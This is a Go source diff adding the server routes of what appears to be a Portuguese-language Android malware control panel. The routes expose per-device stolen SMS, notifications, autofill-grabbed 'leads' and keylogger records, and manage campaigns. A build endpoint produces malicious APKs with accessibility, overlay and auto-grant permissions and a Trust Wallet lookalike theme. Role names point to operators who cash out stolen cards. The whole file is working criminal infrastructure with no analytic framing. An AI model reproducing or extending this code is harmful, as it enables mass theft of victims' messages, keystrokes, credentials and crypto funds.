@@ -1,0 +1,360 @@
+package main
+
+import (
+	"encoding/json"
+	"fmt"
+	"io"
+	"log"
+	"mime/multipart"
+	"net/http"
+	"os"
+	"path/filepath"
+	"strconv"
+	"strings"
+)
+
+// AI, traffic, SMS/notifs/leads/keylog, config, campaigns and builds.
+func registerDataRoutes(mux *http.ServeMux, dep *routeDeps) {
+	mux.HandleFunc("POST /api/ai_analyze", dep.auth.RequireJSON(handleAiAnalyze(dep.hub, dep.sms, dep.store)))
+	mux.HandleFunc("POST /api/ai_traffic", dep.auth.RequireJSON(handleAiTrafficSuggest(dep.store)))
+	mux.HandleFunc("POST /api/traffic/build", dep.auth.RequireJSON(handleTrafficBuild(dep.hub, dep.builder, dep.store)))
+
+	// SMS archive.
+	mux.HandleFunc("GET /api/sms", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		writeJSON(w, http.StatusOK, dep.sms.Load(uid))
+	}))
+
+	// Notification archive.
+	mux.HandleFunc("GET /api/notifs", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		writeJSON(w, http.StatusOK, dep.notifs.Load(uid))
+	}))
+
+	// Leads (AutoFill Grabber).
+	mux.HandleFunc("GET /api/leads", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		writeJSON(w, http.StatusOK, dep.leads.Load(uid))
+	}))
+
+	// Keylogger.
+	mux.HandleFunc("DELETE /api/keylog", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		dep.hub.mu.Lock()
+		d := dep.hub.devices[uid]
+		d.Keylog = nil
+		gs := dep.hub.grabStore
+		dep.hub.mu.Unlock()
+		if gs != nil {
+			gs.SaveKeylog(uid, nil)
+		}
+		writeJSON(w, http.StatusOK, map[string]string{"ok": "1"})
+	}))
+
+	mux.HandleFunc("GET /api/keylog", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		dep.hub.mu.Lock()
+		d, ok := dep.hub.devices[uid]
+		if !ok {
+			// Remote devices carry no keylog in the local roster.
+			dep.hub.mu.Unlock()
+			writeJSON(w, http.StatusOK, []KeylogRecord{})
+			return
+		}
+		recs := d.Keylog
+		dep.hub.mu.Unlock()
+		writeJSON(w, http.StatusOK, recs)
+	}))
+
+	mux.HandleFunc("GET /api/config", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		u := userFromCtx(r)
+		cfg := dep.store.Get()
+		// Workers and bivadores cannot see the Telegram/server config.
+		if u.Role == RoleWorker || u.Role == RoleVbiver {
+			writeJSON(w, http.StatusForbidden, map[string]string{"error": "sem acesso"})
+			return
+		}
+		if u.Role == RoleTrafer {
+			cfg.PublicURL = ""
+			cfg.Domains = nil
+			cfg.Telegram.BotToken = ""
+			cfg.AiKey = ""
+			cfg.ModuleKey = ""
+			cfg.MirrorKey = ""
+			cfg.RedisURL = ""
+		}
+		writeJSON(w, http.StatusOK, cfg)
+	}))
+
+	mux.HandleFunc("GET /api/campaigns", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		writeJSON(w, http.StatusOK, dep.campaigns.PublicList())
+	}))
+
+	mux.HandleFunc("POST /api/campaigns", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		u := userFromCtx(r)
+		if u.Role != RoleOwner && u.Role != RoleAdmin && u.Role != RoleWorker {
+			writeJSON(w, http.StatusForbidden, map[string]string{"error": "sem acesso"})
+			return
+		}
+		var body struct {
+			Name    string `json:"name"`
+			Package string `json:"package"`
+		}
+		if err := json.NewDecoder(io.LimitReader(r.Body, 1<<14)).Decode(&body); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "JSON inválido"})
+			return
+		}
+		c, err := dep.campaigns.Create(body.Name, body.Package, u.Login)
+		if err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": err.Error()})
+			return
+		}
+		log.Printf("campaign created: %s (%s) by %s", c.ID, c.Package, u.Login)
+		writeJSON(w, http.StatusOK, c.Public())
+	}))
+
+	mux.HandleFunc("PATCH /api/campaigns/{id}", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		var body struct {
+			Name string `json:"name"`
+		}
+		if err := json.NewDecoder(io.LimitReader(r.Body, 1<<12)).Decode(&body); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "JSON inválido"})
+			return
+		}
+		if err := dep.campaigns.Rename(r.PathValue("id"), body.Name); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": err.Error()})
+			return
+		}
+		if c := dep.campaigns.Get(r.PathValue("id")); c != nil {
+			writeJSON(w, http.StatusOK, c.Public())
+			return
+		}
+		writeJSON(w, http.StatusOK, map[string]string{"ok": "1"})
+	}))
+
+	mux.HandleFunc("DELETE /api/campaigns/{id}", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		u := userFromCtx(r)
+		if u.Role != RoleOwner && u.Role != RoleAdmin {
+			writeJSON(w, http.StatusForbidden, map[string]string{"error": "sem acesso"})
+			return
+		}
+		id := r.PathValue("id")
+		if dep.builder.CampaignBusy(id) {
+			writeJSON(w, http.StatusConflict, map[string]string{"error": "campanha com compilação em andamento"})
+			return
+		}
+		if err := dep.campaigns.Delete(id); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": err.Error()})
+			return
+		}
+		writeJSON(w, http.StatusOK, map[string]string{"ok": "1"})
+	}))
+
+	mux.HandleFunc("POST /api/config", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		u := userFromCtx(r)
+		if u.Role != RoleOwner && u.Role != RoleAdmin {
+			writeJSON(w, http.StatusForbidden, map[string]string{"error": "sem acesso"})
+			return
+		}
+		var c Config
+		if err := json.NewDecoder(io.LimitReader(r.Body, 1<<16)).Decode(&c); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "JSON inválido"})
+			return
+		}
+		if err := dep.store.Update(c); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": err.Error()})
+			return
+		}
+		log.Printf("config updated: public_url=%s, tg send_info=%v", c.PublicURL, c.Telegram.SendInfo)
+		writeJSON(w, http.StatusOK, dep.store.Get())
+	}))
+
+	mux.HandleFunc("POST /api/build", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		limitBody(w, r, 16<<20)
+		if err := r.ParseMultipartForm(4 << 20); err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "formulário inválido"})
+			return
+		}
+		name := strings.TrimSpace(r.FormValue("name"))
+		if len(name) == 0 || len(name) > 50 {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "nome obrigatório (1 a 50 caracteres)"})
+			return
+		}
+
+		campaignID := strings.TrimSpace(r.FormValue("campaign_id"))
+		if campaignID == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "selecione uma campanha"})
+			return
+		}
+		campaign := dep.campaigns.Get(campaignID)
+		if campaign == nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "campanha não encontrada"})
+			return
+		}
+		versionCode, err := dep.campaigns.AllocateVersionCode(campaign.ID)
+		if err != nil {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": err.Error()})
+			return
+		}
+
+		weightMB := 0
+		if v := strings.TrimSpace(r.FormValue("weight_mb")); v != "" {
+			n, err := strconv.Atoi(v)
+			if err != nil || n < 1 || n > 65 {
+				writeJSON(w, http.StatusBadRequest, map[string]string{"error": "o peso deve ser um número de 1 a 65 (MB)"})
+				return
+			}
+			weightMB = n
+		}
+
+		var avatarPath string
+		var avatarName string
+		var avatarSize int64
+		var avatarField string
+		var file multipart.File
+		var header *multipart.FileHeader
+		fileErr := http.ErrMissingFile
+		for _, field := range []string{"avatar", "icon", "file", "avatar_file"} {
+			f, h, err := r.FormFile(field)
+			if err == nil {
+				file = f
+				header = h
+				avatarField = field
+				fileErr = nil
+				break
+			}
+			if err != http.ErrMissingFile {
+				fileErr = err
+				break
+			}
+		}
+		if fileErr == nil {
+			defer file.Close()
+			if header.Size > 2<<20 {
+				writeJSON(w, http.StatusBadRequest, map[string]string{"error": "avatar maior que 2 MB"})
+				return
+			}
+			ext := strings.ToLower(filepath.Ext(header.Filename))
+			if ext != ".png" && ext != ".jpg" && ext != ".jpeg" {
+				writeJSON(w, http.StatusBadRequest, map[string]string{"error": "o avatar deve ser png ou jpg"})
+				return
+			}
+			tmp, err := os.CreateTemp("uploads", "avatar-*"+ext)
+			if err != nil {
+				writeJSON(w, http.StatusBadRequest, map[string]string{"error": "não foi possível salvar o avatar"})
+				return
+			}
+			written, err := io.Copy(tmp, io.LimitReader(file, 2<<20))
+			if err != nil {
+				tmp.Close()
+				os.Remove(tmp.Name())
+				writeJSON(w, http.StatusBadRequest, map[string]string{"error": "não foi possível salvar o avatar"})
+				return
+			}
+			tmp.Close()
+			avatarPath = tmp.Name()
+			avatarName = header.Filename
+			avatarSize = written
+			log.Printf("build avatar received: field=%s name=%q size=%d tmp=%s", avatarField, avatarName, avatarSize, avatarPath)
+		} else if fileErr != http.ErrMissingFile {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "erro no upload do arquivo"})
+			return
+		} else if r.FormValue("avatar_attached") != "" {
+			// The client attached an avatar but the file never arrived in the multipart
+			// body (dropped upload, proxy, etc.) — do not silently build without an icon.
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "o avatar não chegou ao servidor — tente novamente"})
+			return
+		}
+
+		workerNick := sanitizeAuthStr(strings.TrimSpace(r.FormValue("worker_nick")), 80)
+		permNotif := r.FormValue("perm_notif") != ""
+		permAccess := r.FormValue("perm_access") != ""
+		permOverlay := r.FormValue("perm_overlay") != ""
+		permLocation := r.FormValue("perm_location") != ""
+		permAutoGrant := r.FormValue("auto_grant") != ""
+		uiTheme := r.FormValue("ui_theme")
+		if uiTheme != "trustwallet" {
+			uiTheme = ""
+		}
+		webviewURL := r.FormValue("webview_url")
+		lang := r.FormValue("lang")
+		if lang != "pt" && lang != "en" && lang != "eg" && lang != "ar" && lang != "ru" {
+			lang = "pt"
+		}
+
+		if avatarPath == "" {
+			var fileFields []string
+			if r.MultipartForm != nil {
+				for k, files := range r.MultipartForm.File {
+					fileFields = append(fileFields, fmt.Sprintf("%s:%d", k, len(files)))
+				}
+			}
+			log.Printf("build avatar missing: name=%q avatar_attached=%q file_fields=%v", name, r.FormValue("avatar_attached"), fileFields)
+		}
+
+		job := dep.builder.Submit(name, workerNick, avatarPath, avatarName, avatarSize, uiTheme, webviewURL, lang, weightMB, Perms{
+			Notif:     permNotif,
+			Access:    permAccess,
+			Overlay:   permOverlay,
+			Location:  permLocation,
+			AutoGrant: permAutoGrant,
+		}, campaign, versionCode)
+		writeJSON(w, http.StatusOK, map[string]string{"id": job.ID})
+	}))
+
+	mux.HandleFunc("GET /api/build/status", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		id := r.URL.Query().Get("id")
+		job := dep.builder.Get(id)
+		if job == nil {
+			writeJSON(w, http.StatusNotFound, map[string]string{"error": "job não encontrado"})
+			return
+		}
+		job.mu.Lock()
+		resp := map[string]string{
+			"status":      string(job.Status),
+			"log":         job.logTail(),
+			"name":        job.Name,
+			"error":       job.Err,
+			"ui_theme":    job.UiTheme,
+			"webview_url": job.WebviewURL,
+		}
+		job.mu.Unlock()
+		writeJSON(w, http.StatusOK, resp)
+	}))
+
+}
